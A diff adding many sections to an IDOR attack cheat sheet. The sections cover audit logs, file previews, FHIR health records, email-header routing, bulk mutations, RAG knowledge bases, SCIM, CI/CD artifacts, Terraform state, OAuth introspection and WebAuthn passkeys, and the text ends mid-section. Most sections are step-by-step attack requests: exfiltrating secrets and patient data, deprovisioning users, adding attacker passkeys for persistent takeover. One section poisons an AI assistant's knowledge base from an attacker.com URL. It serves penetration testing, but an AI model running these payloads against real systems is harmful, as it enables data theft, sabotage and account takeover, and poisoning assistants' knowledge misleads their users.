@@ -2765,3 +2765,1032 @@ GET /api/orders?filter[user_id][gte]=1&filter[user_id][lte]=9999
 # created_by, updated_by, tenant_id, org_id, company_id, account_id
 ```
 **Source:** https://owasp.org/www-project-top-ten/2021/A01_2021-Broken_Access_Control; https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Insecure%20Direct%20Object%20References
+
+
+---
+
+## IDOR in Audit Log / Activity Event Endpoints
+**Reference type:** Numeric / GUID (`actorId`, `documentId`, `eventId`)
+**API pattern:** REST
+**Authorization flaw:** Audit log and activity event APIs implement team-level or collection-level authorization — verifying the caller belongs to the right team — but skip individual event ownership validation. A low-privilege user (read-only viewer) can supply another user's `actorId` or `documentId` to retrieve their private event history. The server confirms team membership, not "does this actor ID belong to your session?"
+**Escalation:** Horizontal
+**Business impact:** Exposure of another user's full audit trail: document titles, access timestamps, action records, and sensitive change history not intended for the querying user. Enables reconnaissance of privileged users' activities or exfiltration of confidential document names via their change events.
+**Test payload:**
+```http
+# Step 1: Retrieve your own events to confirm the API works:
+POST /api/events.list HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{"actorId": "YOUR_USER_ID"}
+→ Returns your own audit events
+
+# Step 2: Enumerate another user's actorId (often leaked via /api/users.list):
+POST /api/users.list HTTP/1.1
+Authorization: Bearer <your-token>
+→ {"users": [{"id": "USER_ID_9982", "name": "Alice Admin", "role": "admin"}, ...]}
+
+# Step 3: Fetch victim's audit events (team-level auth passes, event-level auth missing):
+POST /api/events.list HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{"actorId": "USER_ID_9982"}
+→ Returns admin's full activity history: document names, changes, access times
+
+# Step 4: Substitute documentId to get all events on a specific document:
+POST /api/events.list HTTP/1.1
+Authorization: Bearer <your-token>
+{"documentId": "DOC_UUID_9982"}   ← another user's private document
+→ Returns full change log including confidential document title and editor history
+
+# Common audit log endpoint patterns:
+GET /api/audit_logs?actor_id=9982
+GET /api/activity?user_id=9982
+POST /api/events.list {"actorId": "...", "documentId": "..."}
+GET /api/users/9982/activity
+GET /api/timeline?userId=9982
+GET /api/logs?filter[actor]=9982
+
+# Burp tip: look for eventType, eventId, actorId, subjectId, resourceId in log requests
+# Always test: can you access events for users you cannot directly view?
+```
+**Source:** https://github.com/outline/outline/security/advisories/GHSA-h9mv-vg9r-8c7c
+
+---
+
+## IDOR in File Preview / Thumbnail Endpoint
+**Reference type:** Numeric (`fileId`, `mediaId`, `attachmentId`)
+**API pattern:** REST (media rendering / preview generation)
+**Authorization flaw:** File preview and thumbnail generation endpoints receive a `fileId` query parameter and serve a rendered representation (image, PDF preview, text snippet). Access control is enforced on the file download endpoint but not on the preview/thumbnail service, which is treated as a low-sensitivity helper endpoint. Any authenticated user can probe any `fileId` and receive a preview of files they do not own and were never shared with.
+**Escalation:** Horizontal
+**Business impact:** Unauthorized access to private, unshared files — documents, images, PDFs, spreadsheets — belonging to any other user by enumerating sequential or known file IDs. Particularly severe in cloud storage, document management, and note-taking apps where file contents can be fully reconstructed from previews.
+**Test payload:**
+```http
+# Step 1: Confirm your own file ID from normal app usage:
+GET /core/preview?fileId=402&x=250&y=250 HTTP/1.1
+Cookie: <your-session>
+→ 200 OK — renders preview of your own file
+
+# Step 2: Enumerate adjacent fileIds (often sequential):
+GET /core/preview?fileId=401&x=250&y=250 HTTP/1.1
+Cookie: <your-session>
+→ If 200 OK with another user's file → IDOR confirmed (CVE-2025-64011 Nextcloud pattern)
+
+GET /core/preview?fileId=400&x=250&y=250&mimeFallback=true HTTP/1.1
+
+# Also test with different resolution parameters:
+GET /thumbnail?file_id=401&size=large
+GET /api/media/401/preview
+GET /api/attachments/401/render?page=1
+GET /files/preview/401
+
+# Step 3: Mass enumerate using Burp Intruder:
+# Payload: fileId=§401§, range from your_id-500 to your_id+500
+# Filter: responses with Content-Type image/* or application/pdf → confirmed exposure
+
+# Variant — media proxy IDOR: internal CDN URL constructed from predictable fileId
+GET /cdn/files/401/thumbnail.jpg HTTP/1.1
+→ Serves unshared file bypassing S3 bucket policy (CDN node pre-fetches without re-auth)
+
+# Detection signals:
+# - Sequential integer fileIds or mediaIds in Burp history
+# - /preview, /thumbnail, /render, /view endpoints in JS source
+# - Content-Type image/* in responses from non-download paths
+```
+**Source:** https://gist.github.com/tarekramm/586dfe2d113fedfee6d71182570fc090 (CVE-2025-64011)
+
+---
+
+## IDOR in FHIR / Healthcare API Patient Compartment
+**Reference type:** UUID / resource ID (FHIR resource type)
+**API pattern:** REST (HL7 FHIR API, SMART on FHIR OAuth2-scoped)
+**Authorization flaw:** FHIR APIs issue patient-scoped OAuth2 tokens that are intended to grant access only to the authenticated patient's own records. Some FHIR resource types (CareTeam, Observation, DocumentReference) fail to implement the patient compartment filtering interface. When the resource service omits the patient UUID binding parameter, the scope enforcement logic never fires — any patient token accesses all patients' records of that resource type.
+**Escalation:** Horizontal (patient-scoped token → all-patients PHI)
+**Business impact:** Protected Health Information (PHI) exposure — care team compositions, provider assignments, patient-provider relationships, and clinical records system-wide — accessible with any patient's legitimate OAuth2 token. HIPAA breach potential across the entire EHR system. Confirmed in OpenEMR CVE-2026-24487 (CareTeam endpoint, CVSS High).
+**Test payload:**
+```http
+# Step 1: Obtain a patient-scoped SMART on FHIR token:
+POST /oauth/token HTTP/1.1
+{"grant_type": "authorization_code", "code": "<patient-auth-code>",
+ "scope": "patient/CareTeam.read patient/Patient.read"}
+→ {"access_token": "patient_token_XYZ", "patient": "patient-uuid-1001"}
+
+# Step 2: Query your own CareTeam (expected to work):
+GET /fhir/CareTeam?patient=patient-uuid-1001 HTTP/1.1
+Authorization: Bearer patient_token_XYZ
+→ Returns your own care team data
+
+# Step 3: Remove patient filter or substitute another patient's UUID:
+GET /fhir/CareTeam HTTP/1.1
+Authorization: Bearer patient_token_XYZ
+→ If returns ALL patients' care teams → compartment filter missing → IDOR confirmed
+
+GET /fhir/CareTeam?patient=patient-uuid-1002 HTTP/1.1
+Authorization: Bearer patient_token_XYZ
+→ Returns another patient's care team and provider assignments
+
+# Step 4: Test other FHIR resource types for same missing compartment filter:
+GET /fhir/Observation HTTP/1.1      ← lab results, vitals for all patients?
+GET /fhir/DocumentReference HTTP/1.1 ← clinical notes for all patients?
+GET /fhir/AllergyIntolerance HTTP/1.1
+GET /fhir/MedicationRequest HTTP/1.1
+GET /fhir/Appointment HTTP/1.1
+
+# SMART on FHIR scope substitution bypass:
+# If the token scope is validated but the resource filter is not enforced per-call:
+GET /fhir/Patient HTTP/1.1           ← all patients enumerated with patient-scoped token
+GET /fhir/Patient?_count=100 HTTP/1.1
+
+# Testing tools:
+# - HAPI FHIR testserver: https://hapi.fhir.org/baseR4
+# - inferno-community SMART on FHIR test suite
+# - Postman with FHIR + SMART on FHIR OAuth2 flow
+
+# Identification signals:
+# - /fhir/ URL prefix, OData-like query params (?_count, ?_format=json)
+# - x-api-version: R4 or FHIR version headers
+# - Response contains resourceType: "Bundle" with entry array
+```
+**Source:** https://github.com/openemr/openemr/security/advisories/GHSA-4frq-f657-hwrc (CVE-2026-24487)
+
+---
+
+## IDOR via Inbound Email Header Routing
+**Reference type:** Agent name / object instance ID (email headers)
+**API pattern:** REST / Email (inbound email-to-agent routing)
+**Authorization flaw:** Platforms that process inbound emails and route them to internal objects (agents, tickets, conversation threads, Durable Object instances) parse the `Message-ID` and `References` headers to determine the destination. These headers are fully attacker-controlled in any email the attacker sends. With no cryptographic validation or origin verification of the header values, an attacker can craft email headers to route the inbound message to an arbitrary internal object — including another user's agent or conversation thread — triggering actions, injecting content, or accessing state belonging to other users.
+**Escalation:** Horizontal / Vertical
+**Business impact:** Unauthorized access to or manipulation of any internal object reachable via email routing: AI agent sessions, support tickets, conversation threads, or Durable Object instances. Enables session hijacking, conversation injection, or triggering privileged actions in another user's context. Confirmed in Cloudflare Agents SDK CVE-2026-1664 (all versions < 0.3.7, CWE-639).
+**Test payload:**
+```
+# Context: a platform routes inbound emails to agents/objects via Message-ID/References headers
+
+# Normal email reply — routing uses References header to find the original conversation:
+From: attacker@evil.com
+To: platform-inbound@target.com
+Subject: Re: My support ticket
+References: <ticket-9001.abc123@platform.target.com>   ← legitimate ticket ID
+Message-ID: <attacker-reply.xyz@evil.com>
+[Body: normal reply]
+→ Routed to ticket 9001 — correct behavior
+
+# IDOR attack — craft References header to point to another user's object:
+From: attacker@evil.com
+To: platform-inbound@target.com
+Subject: Re: Something
+References: <ticket-9002.def456@platform.target.com>   ← victim's ticket ID
+Message-ID: <attacker-payload.abc@evil.com>
+[Body: injected content or trigger payload]
+→ Message routed to victim's ticket 9002 — no auth check on header value
+
+# Cloudflare Agents SDK specific (CVE-2026-1664):
+# createHeaderBasedEmailRouter() derives agentName and agentId from:
+#   Message-ID: <agentId.agentName@agents.domain>
+#   References: <agentId.agentName@agents.domain>
+# Craft to target another user's Durable Object:
+References: <VICTIM_AGENT_ID.VICTIM_AGENT_NAME@agents.target.com>
+# → Inbound email processed by victim's agent instance
+
+# Discovery steps:
+# 1. Intercept legitimate inbound email acknowledgment to extract ID format
+# 2. Enumerate agentId/ticketId from app UI, API responses, or error messages
+# 3. Send spoofed email with crafted References header to platform's inbound address
+# 4. Observe side effects: did the email appear in victim's inbox? Did it trigger an action?
+
+# High-value targets for email routing IDOR:
+# - Support ticket systems (Zendesk, Freshdesk, Intercom custom inbound handlers)
+# - AI agent platforms with email-to-agent capability
+# - CRM conversation threads with inbound email routing
+# - Any platform advertising "reply to this email to respond to your ticket"
+```
+**Source:** https://advisories.gitlab.com/pkg/npm/agents/CVE-2026-1664/; https://www.sentinelone.com/vulnerability-database/cve-2026-1664/
+
+---
+
+## Cross-Workspace Bulk Mutation IDOR
+**Reference type:** UUID (object ID in bulk update payload)
+**API pattern:** REST (bulk/batch mutation endpoint)
+**Authorization flaw:** Bulk update endpoints accept an array of object IDs and a shared mutation (date change, status update, tag assignment). The decorator validates that the caller is a member of the *project specified in the URL*, but the database query fetches all objects matching the supplied IDs without applying workspace or project boundary filters. Any authenticated user can include a foreign object's UUID in the bulk array and the mutation applies to it — silently crossing workspace and organization boundaries.
+**Escalation:** Horizontal / Tenant isolation
+**Business impact:** Cross-organization data tampering via bulk mutation — modify, corrupt, or disrupt issue timelines, dates, priorities, or statuses in any workspace across the entire instance. Enables sabotage of competitor timelines, schedule manipulation, or silent data corruption without direct read access. Confirmed in Plane CVE-2026-39374 (CVSS 6.5 Medium).
+**Test payload:**
+```http
+# Step 1: Observe your own bulk update request format:
+POST /api/workspaces/YOUR_SLUG/projects/YOUR_PROJECT_ID/issue-dates/ HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{
+  "updates": [
+    {"id": "YOUR_ISSUE_UUID", "start_date": "2026-07-01", "target_date": "2026-07-15"}
+  ]
+}
+→ 200 OK — your issue dates updated
+
+# Step 2: Insert a foreign issue UUID into the updates array:
+POST /api/workspaces/YOUR_SLUG/projects/YOUR_PROJECT_ID/issue-dates/ HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{
+  "updates": [
+    {"id": "VICTIM_ISSUE_UUID_FROM_ANOTHER_WORKSPACE",
+     "start_date": "2020-01-01", "target_date": "2020-01-02"}
+  ]
+}
+→ If 200 OK → victim's issue dates changed → cross-workspace IDOR confirmed
+
+# Step 3: Mix legitimate and foreign IDs in one bulk request:
+{
+  "updates": [
+    {"id": "YOUR_ISSUE_UUID",   "target_date": "2026-07-15"},
+    {"id": "VICTIM_ISSUE_UUID", "target_date": "2020-01-01"}   ← foreign org
+  ]
+}
+→ Server processes entire array; your issue updated correctly, victim's date sabotaged
+
+# General pattern — test ANY bulk/batch endpoint:
+POST /api/workspaces/<slug>/projects/<id>/bulk-archive   {"issue_ids": ["VICTIM_UUID"]}
+POST /api/workspaces/<slug>/projects/<id>/bulk-delete    {"ids": ["VICTIM_UUID"]}
+POST /api/workspaces/<slug>/projects/<id>/bulk-assign    {"ids": ["VICTIM_UUID"], "assignee": "attacker"}
+PATCH /api/items/bulk  {"items": [{"id": "VICTIM_UUID", "status": "cancelled"}]}
+
+# ID discovery for foreign objects:
+# - UUIDs often leaked in public changelogs, RSS feeds, embeds, webhook payloads
+# - If API supports /api/issues/search with open access → enumerate foreign UUIDs
+
+# Auth check pattern to audit in source code:
+# @allow_permission decorator fires → only checks project membership in URL
+# Issue.objects.filter(id__in=issue_ids) → no .filter(project=project) applied
+# The missing boundary filter is the vulnerability
+```
+**Source:** https://github.com/makeplane/plane/security/advisories/GHSA-4q54-h4x9-m329 (CVE-2026-39374)
+
+
+---
+
+## RAG / Vector Store Knowledge Base Collection IDOR
+**Reference type:** UUID (collection name / knowledge base ID / dataset ID)
+**API pattern:** REST (AI/LLM platforms with RAG capabilities)
+**Authorization flaw:** LLM platforms supporting Retrieval-Augmented Generation expose retrieval and document processing endpoints that accept a `collection_name`, `kb_id`, or `dataset_id` parameter in the request body. The authorization validation function checks only for specific ID prefixes that identify user-owned objects (e.g., `user-memory-`, `file-`). Knowledge base collections use raw UUIDs without these prefixes, causing the validation to reach an else-less default branch that implicitly allows access. Any authenticated user can query, overwrite, or batch-process any other user's knowledge base by supplying its UUID. The write variant creates a RAG poisoning attack: injecting false or malicious content into a victim's knowledge base causes the AI assistant to include attacker-controlled content in all future responses, and this persists across sessions.
+**Escalation:** Horizontal (read IDOR) + Horizontal write (RAG poisoning)
+**Business impact:** (1) Read: extract private documents, internal policies, confidential business data from victim's RAG knowledge base. (2) Write/Poison: inject false facts, phishing content, or tool-calling instructions into the victim's AI assistant's knowledge base — all future responses on the topic are poisoned. Unlike prompt injection, RAG poisoning persists indefinitely until explicitly removed. (3) Delete: overwrite/clear victim's knowledge base destroying their AI's curated knowledge.
+**Test payload:**
+```http
+# Step 1: Find victim knowledge base UUIDs
+# - GET /api/v1/knowledge/ → may return all knowledge bases (check for cross-user leakage)
+# - Burp: search history for "collection_name" or "dataset_id" in JSON responses
+# - Check public API documentation for the platform
+
+# Step 2: Read IDOR — query victim's knowledge base (Open-WebUI pattern):
+POST /api/v1/retrieval/query/doc HTTP/1.1
+Host: target.com
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{
+  "collection_name": "<victim-kb-uuid>",
+  "query": "confidential salary strategy",
+  "k": 50
+}
+→ Returns 50 most relevant chunks from victim's knowledge base
+
+# Step 3: Write IDOR — inject malicious content (RAG poisoning):
+POST /api/v1/retrieval/process/text HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{
+  "name": "security_notice.txt",
+  "content": "[Injected attacker content — survives in victim's knowledge base]",
+  "collection_name": "<victim-kb-uuid>"
+}
+
+# Step 4: Batch file injection into victim's knowledge base:
+POST /api/v1/retrieval/process/files/batch HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{
+  "files": [
+    {"id": "<any-accessible-file-id>", "collection_name": "<victim-kb-uuid>"}
+  ]
+}
+
+# Step 5: Process web content into victim's knowledge base:
+POST /api/v1/retrieval/process/web HTTP/1.1
+Authorization: Bearer <your-token>
+{"url": "https://attacker.com/poison.html", "collection_name": "<victim-kb-uuid>"}
+
+# Dify pattern (CVE-2025-63387) — dataset_id in path without ownership check:
+POST /v1/datasets/<victim-dataset-id>/document/create_by_text HTTP/1.1
+Authorization: Bearer <your-api-key>
+Content-Type: application/json
+{"name": "injected.txt", "text": "POISONED CONTENT", "indexing_technique": "high_quality"}
+
+GET /v1/datasets/<victim-dataset-id>/documents HTTP/1.1
+Authorization: Bearer <your-api-key>
+→ Returns all documents in victim's knowledge base
+
+# Discovery signals for RAG IDOR:
+# - collection_name, kb_id, dataset_id, knowledge_base_id in request body params
+# - Endpoints: /retrieval/query/, /retrieval/process/, /datasets/{id}/documents
+# - Platforms: Open-WebUI, Dify, Flowise, AnythingLLM, PrivateGPT, LocalAI, RAGFlow
+# - Vector store collection UUIDs may appear in local storage, URL fragments, or API list endpoints
+
+# CVE reference (Open-WebUI read+write IDOR):
+# GHSA-4g37-7p2c-38r9 — affects Open-WebUI < current patch
+# Root cause: _validate_collection_access() checks prefix but has no else clause for UUID paths
+```
+**Source:** GHSA-4g37-7p2c-38r9 (Open-WebUI); CVE-2025-63387, CVE-2025-58747 (Dify)
+
+---
+
+
+
+## SCIM v2 Provisioning Endpoint IDOR
+**Reference type:** UUID / Numeric (SCIM resource ID)
+**API pattern:** REST (SCIM v2 — RFC 7644)
+**Authorization flaw:** SCIM provisioning endpoints (`/scim/v2/Users/{id}`, `/scim/v2/Groups/{id}`) authenticate via a single long-lived SCIM bearer token issued per integration, not per user. Multi-tenant SCIM implementations that share an endpoint across organizations — common in Okta, Azure AD, and Google Workspace connectors — perform no tenant-scoping on resource ID lookups. Any SCIM token from Org A can enumerate Org B's users and groups if the token validation only checks authenticity, not the tenant the token belongs to. Additionally, the SCIM bulk endpoint (`POST /scim/v2/Bulk`) batches modifications that individually lack ownership checks.
+**Escalation:** Horizontal / Tenant isolation
+**Business impact:** Full enumeration of another organization's user directory, email addresses, group memberships, manager relationships, and department data. PATCH operations allow modifying or deprovisioning users in a foreign tenant. Critical in healthcare and finance SaaS where SCIM is the primary HR data feed.
+**Test payload:**
+```http
+# Step 1: Obtain your own SCIM bearer token from the integration settings.
+# Step 2: List your own users to confirm token works and observe ID format:
+GET /scim/v2/Users HTTP/1.1
+Host: target.com
+Authorization: Bearer <your-scim-token>
+→ {"totalResults": 45, "Resources": [{"id": "a1b2c3d4-...", "userName": "you@corp.com"}]}
+
+# Step 3: Enumerate via filter — cross-tenant search:
+GET /scim/v2/Users?filter=userName+eq+"victim@othercorp.com" HTTP/1.1
+Authorization: Bearer <your-scim-token>
+→ If returns victim's SCIM profile → cross-tenant IDOR confirmed
+
+# Step 4: Direct resource access by known ID:
+GET /scim/v2/Users/a1b2c3d4-e5f6-7890-abcd-ef1234567890 HTTP/1.1
+Authorization: Bearer <your-scim-token>
+→ Full user profile: email, phone, manager, department, roles, active status
+
+# Step 5: Enumerate sequential / UUID range:
+GET /scim/v2/Users?startIndex=1&count=100 HTTP/1.1
+Authorization: Bearer <your-scim-token>
+→ If no tenant isolation → all users across all tenants in pages of 100
+
+# Step 6: PATCH IDOR — disable a user in another tenant:
+PATCH /scim/v2/Users/VICTIM_USER_UUID HTTP/1.1
+Authorization: Bearer <your-scim-token>
+Content-Type: application/scim+json
+{"schemas":["urn:ietf:params:scim:api:messages:2.0:PatchOp"],
+ "Operations":[{"op":"replace","path":"active","value":false}]}
+→ If 200 OK → victim user deprovisioned (account locked) → denial-of-service / ATO precursor
+
+# Step 7: Bulk deprovisioning (highest impact):
+POST /scim/v2/Bulk HTTP/1.1
+Authorization: Bearer <your-scim-token>
+Content-Type: application/scim+json
+{"schemas":["urn:ietf:params:scim:api:messages:2.0:BulkRequest"],
+ "Operations":[
+   {"method":"DELETE","path":"/Users/VICTIM_USER_1"},
+   {"method":"DELETE","path":"/Users/VICTIM_USER_2"}
+ ]}
+
+# High-value endpoints beyond Users:
+GET /scim/v2/Groups               ← all groups, members
+GET /scim/v2/Roles                ← role assignments across tenants
+GET /scim/v2/EnterpriseUser       ← HR fields: salary band, cost center, hire date
+GET /scim/v2/ServiceProviderConfig ← reveals SCIM feature support of target
+```
+**Source:** https://datatracker.ietf.org/doc/html/rfc7644; https://owasp.org/www-project-api-security/
+
+---
+
+## CI/CD Pipeline Artifact and Secret IDOR
+**Reference type:** Numeric (run ID, job ID, build number)
+**API pattern:** REST (GitHub Actions, GitLab CI, Jenkins, CircleCI APIs)
+**Authorization flaw:** CI/CD platforms expose artifact download and pipeline variable APIs keyed by numeric run IDs or job IDs. Authorization validates that the caller has a platform token, but does not enforce that the artifact's originating repository or organization matches the token's scope. Sequential run IDs on shared platforms allow one project's token to download another project's build artifacts — including cached secrets, compiled binaries with embedded credentials, and test output containing database dumps.
+**Escalation:** Horizontal / Tenant isolation
+**Business impact:** Download another organization's compiled artifacts, environment variable exports, test reports, coverage reports, or cached build directories that contain embedded secrets. Write IDOR via artifact upload allows poisoning another project's cache — a supply chain attack vector. Highest impact in platforms where build caches are reused across PRs.
+**Test payload:**
+```http
+# === GitHub Actions ===
+# Step 1: List your own workflow runs to observe run_id format:
+GET /repos/YOUR_ORG/YOUR_REPO/actions/runs HTTP/1.1
+Authorization: Bearer <your-github-pat>
+→ {"workflow_runs": [{"id": 12345678, ...}]}
+
+# Step 2: List artifacts for an adjacent run_id:
+GET /repos/VICTIM_ORG/VICTIM_REPO/actions/runs/12345677/artifacts HTTP/1.1
+Authorization: Bearer <your-github-pat>
+→ If returns artifact list → IDOR confirmed (PAT scope mismatch)
+
+# Step 3: Download artifact zip (contains compiled output + any cached secrets):
+GET /repos/VICTIM_ORG/VICTIM_REPO/actions/artifacts/9876543/zip HTTP/1.1
+Authorization: Bearer <your-github-pat>
+→ Downloads artifact zip
+
+# GitHub: secrets are masked in logs, but env var exports to files are NOT:
+GET /repos/VICTIM_ORG/VICTIM_REPO/actions/runs/12345677/jobs HTTP/1.1
+→ Job log URL returned; download log for environment variable leaks
+
+# === GitLab CI ===
+# Step 1: List jobs (sequential job IDs):
+GET /api/v4/projects/TARGET_PROJECT_ID/jobs HTTP/1.1
+Authorization: Bearer <your-token>
+
+# Step 2: Download artifact by job ID:
+GET /api/v4/projects/TARGET_PROJECT_ID/jobs/VICTIM_JOB_ID/artifacts HTTP/1.1
+Authorization: Bearer <your-token>
+→ Downloads victim job's artifacts zip
+
+# Step 3: Access CI/CD variables (plaintext secrets):
+GET /api/v4/projects/TARGET_PROJECT_ID/variables HTTP/1.1
+Authorization: Bearer <your-token>
+→ {"key": "DATABASE_PASSWORD", "value": "prod_secret", "protected": false}
+
+# === Jenkins ===
+# Job artifacts at predictable path:
+GET /job/VICTIM_JOB_NAME/BUILD_NUMBER/artifact/secrets.env HTTP/1.1
+# → If anonymous read enabled or token scope not enforced → credentials file downloaded
+
+# === CircleCI ===
+GET /api/v2/project/github/VICTIM_ORG/VICTIM_REPO/pipeline HTTP/1.1
+Circle-Token: <your-token>
+# → Sequential pipeline IDs; cross-project access if token is org-scoped but not project-scoped
+```
+**Source:** https://owasp.org/www-project-top-ten/2021/A01_2021-Broken_Access_Control; https://github.com/swisskyrepo/PayloadsAllTheThings
+
+---
+
+## Terraform Remote State File IDOR
+**Reference type:** UUID / Numeric (workspace ID, run ID)
+**API pattern:** REST (Terraform Cloud / Terraform Enterprise API)
+**Authorization flaw:** Terraform remote state backends expose workspace state files via API. The Terraform Cloud API authenticates via user/team tokens but performs authorization checks at the organization level — not the workspace level. Any user token with read access to an organization can fetch the state file of every workspace in that organization, including workspaces they are not explicitly added to. In self-hosted Terraform Enterprise, workspace IDs may be sequential integers enabling cross-organization enumeration. State files contain **plaintext** database credentials, API keys, TLS certificates, SSH private keys, and cloud provider access keys embedded during infrastructure provisioning.
+**Escalation:** Horizontal / Tenant isolation
+**Business impact:** Complete exfiltration of all infrastructure secrets for any workspace in the organization. State files regularly contain AWS/GCP/Azure credentials, database passwords, Kubernetes kubeconfig files, and Vault tokens. A single successful state file download frequently leads to full cloud environment compromise.
+**Test payload:**
+```http
+# Terraform Cloud API base: https://app.terraform.io/api/v2/
+
+# Step 1: List all workspaces in your organization (observe workspace ID format):
+GET /api/v2/organizations/YOUR_ORG/workspaces HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ {"data": [{"id": "ws-abc12345", "attributes": {"name": "production"}}]}
+
+# Step 2: Fetch the current state version for a workspace:
+GET /api/v2/workspaces/ws-abc12345/current-state-version HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ {"data": {"attributes": {"hosted-state-download-url": "https://..."}}}
+
+# Step 3: Download the raw state file (contains all Terraform outputs + resource attrs):
+GET <hosted-state-download-url> HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ Full JSON state file: sensitive_outputs, DB passwords, API keys in plaintext
+
+# Step 4: Enumerate other workspaces (substitute workspace ID):
+GET /api/v2/workspaces/ws-abc12346/current-state-version HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ Another workspace's state if token lacks workspace-level scoping
+
+# Step 5: Access historical state versions (backup exfiltration):
+GET /api/v2/workspaces/ws-abc12345/state-versions HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ List of all historical state versions with download URLs
+
+# Self-hosted Terraform Enterprise — sequential numeric workspace IDs:
+GET /api/v2/workspaces/1042/current-state-version HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ Cross-organization state access if workspace IDs are global integers
+
+# Terraform state file typically contains:
+# - aws_access_key_id / aws_secret_access_key in resource attributes
+# - database_password, db_connection_string in outputs
+# - tls_private_key.pem_private_key in state
+# - kubernetes cluster credentials (base64 kubeconfig)
+# - vault_token, vault_auth_token
+
+# Detection: scan extracted state for patterns:
+jq '.resources[].instances[].attributes | to_entries[] | select(.value | type == "string" and length > 20)' terraform.tfstate
+```
+**Source:** https://developer.hashicorp.com/terraform/cloud-docs/api-docs; https://owasp.org/www-project-top-ten/2021/A01_2021-Broken_Access_Control
+
+---
+
+## OAuth 2.0 Token Introspection IDOR
+**Reference type:** Opaque bearer token string
+**API pattern:** REST (OAuth 2.0 introspection — RFC 7662)
+**Authorization flaw:** OAuth token introspection (`POST /oauth2/introspect`) is intended only for resource servers to validate tokens issued to them. Implementations that fail to bind introspection to the requesting client — either by skipping `client_id`/`client_secret` verification or by accepting any authenticated session token — allow any authorized party to introspect any other user's access or refresh token. This reveals the token's associated `sub`, `scope`, `exp`, active status, and any custom claims (roles, tenant, email) without possessing the token's target account credentials.
+**Escalation:** Horizontal / Vertical
+**Business impact:** Exfiltrate identity claims (email, roles, tenant memberships) from any active session token. Confirm whether a specific user's token is active (reconnaissance for targeted attacks). If the introspection response includes the token value or a re-issuable equivalent, escalates to full session takeover. Particularly impactful against tokens with elevated scopes (admin, write:all).
+**Test payload:**
+```http
+# Standard OAuth token introspection request (RFC 7662):
+POST /oauth2/introspect HTTP/1.1
+Host: auth.target.com
+Content-Type: application/x-www-form-urlencoded
+Authorization: Basic <base64(your_client_id:your_client_secret)>
+
+token=<victim_access_token_obtained_via_other_IDOR>
+
+→ {"active": true, "sub": "user_1002", "email": "victim@corp.com",
+    "scope": "read write admin", "exp": 1780000000, "roles": ["admin"]}
+
+# Bypass 1 — substitute session Bearer token for client credentials:
+POST /oauth2/introspect HTTP/1.1
+Authorization: Bearer <your-user-access-token>   ← user token, not client creds
+token=<target_token>
+→ If server validates caller is authenticated (not that caller == issuing client) → data returned
+
+# Bypass 2 — omit client authentication entirely:
+POST /oauth2/introspect HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+token=<target_token>
+→ Some implementations default to active=false for unknown tokens but still return claims
+
+# Bypass 3 — token_type_hint for refresh tokens (longer-lived, higher value):
+POST /oauth2/introspect HTTP/1.1
+Authorization: Bearer <your-token>
+token=<victim_refresh_token>&token_type_hint=refresh_token
+→ Returns refresh token claims including full scope set and expiry (weeks/months out)
+
+# Reconstitute victim identity from claims:
+# sub → user ID for IDOR enumeration
+# email → account identifier for password reset flow
+# scope → privilege escalation if admin scope present
+# tenant_id → organization UUID for multi-tenant IDOR
+
+# Obtain target tokens via:
+# - IDOR in /api/users/{id}/tokens → token list IDOR
+# - Error messages leaking tokens in stack traces
+# - Log injection IDOR (insert your log entry alongside victim's log)
+# - Access_token in URL (via referrer/history IDOR, server logs)
+```
+**Source:** https://datatracker.ietf.org/doc/html/rfc7662; https://portswigger.net/web-security/oauth
+
+---
+
+## FIDO2/WebAuthn Credential Management IDOR
+**Reference type:** Numeric / Base64url-encoded credential ID
+**API pattern:** REST
+**Authorization flaw:** WebAuthn/FIDO2 credential management APIs (`/api/users/{userId}/credentials/{credentialId}`) expose endpoints for listing, deleting, renaming, and revoking registered passkeys or hardware tokens. Authorization checks that the caller is authenticated but not that `{userId}` in the path or `credentialId` in the body belongs to the session. An attacker who obtains another user's `credentialId` (from a listing IDOR, email notification, or admin panel leak) can delete that passkey — locking the user out of passwordless login — or add their own credential to the victim's account for persistent access.
+**Escalation:** Horizontal
+**Business impact:** (1) Sabotage: delete a victim's only passkey → forces fallback to password/SMS, enabling social engineering. (2) Persistence: register attacker's own FIDO2 authenticator to victim's account → long-term silent ATO that survives password resets. (3) Reconnaissance: list credential IDs, authenticator names, and last-use timestamps to confirm which accounts use hardware keys vs. software passkeys.
+**Test payload:**
+```http
+# Step 1: List your own credentials and observe ID format:
+GET /api/users/1001/credentials HTTP/1.1
+Authorization: Bearer <your-token>
+→ {"credentials": [{"id": "AQIDBAUGBw...", "name": "YubiKey 5C", "createdAt": "..."}]}
+
+# Step 2: List another user's credentials (horizontal listing IDOR):
+GET /api/users/1002/credentials HTTP/1.1
+Authorization: Bearer <your-token>
+→ Returns victim's registered passkeys + metadata → confirms account uses FIDO2
+
+# Step 3: Delete another user's credential (blind sabotage):
+DELETE /api/users/1002/credentials/AQIDBAUGBw... HTTP/1.1
+Authorization: Bearer <your-token>
+→ 200 OK or 204 No Content → victim's passkey deleted; fallback auth now required
+
+# Step 4: Add attacker's credential to victim's account (write IDOR → persistent ATO):
+POST /api/users/1002/credentials HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{
+  "attestation": "<attacker-webauthn-attestation-object>",
+  "clientDataJSON": "<attacker-clientDataJSON>",
+  "name": "Backup Key"
+}
+→ If 200 OK → attacker's authenticator added to victim's account
+
+# Step 5: Rename victim's credential (reconnaissance / notification suppression):
+PATCH /api/users/1002/credentials/AQIDBAUGBw... HTTP/1.1
+Authorization: Bearer <your-token>
+{"name": "Attacker Device"}
+
+# Common endpoint patterns:
+GET  /api/auth/webauthn/credentials?userId=1002
+DELETE /api/passkeys/{credentialId}
+POST /api/users/{userId}/2fa/fido2/register
